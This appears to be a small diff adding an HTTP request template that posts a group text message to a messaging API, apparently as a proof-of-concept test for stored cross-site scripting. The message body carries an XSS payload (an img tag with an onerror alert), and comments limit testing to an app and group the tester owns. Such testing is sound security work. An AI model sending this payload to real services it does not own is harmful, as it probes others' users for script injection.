@@ -1,0 +1,11 @@
+POST /v3.0/messages
+appId: <your-app-id>   (test on an application you own only)
+Content-Type: application/json
+
+{
+  "receiverType": "group",
+  "receiver": "<groupId-you-own>",
+  "category": "message",
+  "type": "text",
+  "data": { "text": "<img src=x onerror=alert(document.domain)>" }
+}
